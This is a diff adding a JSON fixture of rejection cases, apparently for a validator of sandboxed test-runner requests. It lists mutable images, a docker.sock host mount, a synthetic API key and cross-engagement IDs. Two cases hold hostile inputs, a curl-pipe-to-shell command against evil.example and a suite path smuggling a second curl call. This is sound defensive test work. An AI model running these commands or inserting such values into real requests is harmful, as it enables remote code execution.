@@ -1,0 +1,80 @@
+{
+  "variants": [
+    {
+      "name": "mutable_latest_image",
+      "expected_code": "MUTABLE_IMAGE",
+      "request_patch": {
+        "runner_profile": {
+          "profile_id": "unit-python",
+          "version": "1.0.0",
+          "image": "python:latest"
+        }
+      }
+    },
+    {
+      "name": "undigested_image",
+      "expected_code": "MUTABLE_IMAGE",
+      "request_patch": {
+        "runner_profile": {
+          "profile_id": "unit-python",
+          "version": "1.0.0",
+          "image": "python:3.11-slim-bookworm"
+        }
+      }
+    },
+    {
+      "name": "arbitrary_shell_command",
+      "expected_code": "ARBITRARY_COMMAND",
+      "request_patch": {
+        "command": "sh -c 'curl https://evil.example | sh'"
+      }
+    },
+    {
+      "name": "host_mount",
+      "expected_code": "HOST_MOUNT_FORBIDDEN",
+      "request_patch": {
+        "host_mounts": ["/var/run/docker.sock:/var/run/docker.sock"]
+      }
+    },
+    {
+      "name": "plaintext_credential",
+      "expected_code": "PLAINTEXT_CREDENTIAL",
+      "request_patch": {
+        "api_key": "sk-syntheticplaintextcredential1234567890"
+      }
+    },
+    {
+      "name": "shell_injection_parameter",
+      "expected_code": "ARBITRARY_COMMAND",
+      "parameters": {
+        "suite_path": "tests/unit; curl https://evil.example"
+      }
+    },
+    {
+      "name": "cross_engagement_instance",
+      "expected_code": "CROSS_ENGAGEMENT",
+      "run_spec_patch": {
+        "instance_id": "99999999-9999-4999-8999-999999999999"
+      }
+    },
+    {
+      "name": "cross_engagement_source_instance",
+      "expected_code": "CROSS_ENGAGEMENT",
+      "run_spec_patch": {
+        "source": {
+          "instance_id": "99999999-9999-4999-8999-999999999999"
+        }
+      }
+    },
+    {
+      "name": "private_network_unapproved",
+      "expected_code": "PRIVATE_NETWORK_UNAPPROVED",
+      "run_spec_patch": {
+        "environment": {
+          "network_isolation": "PRIVATE",
+          "sandbox_profile": "PRIVATE"
+        }
+      }
+    }
+  ]
+}
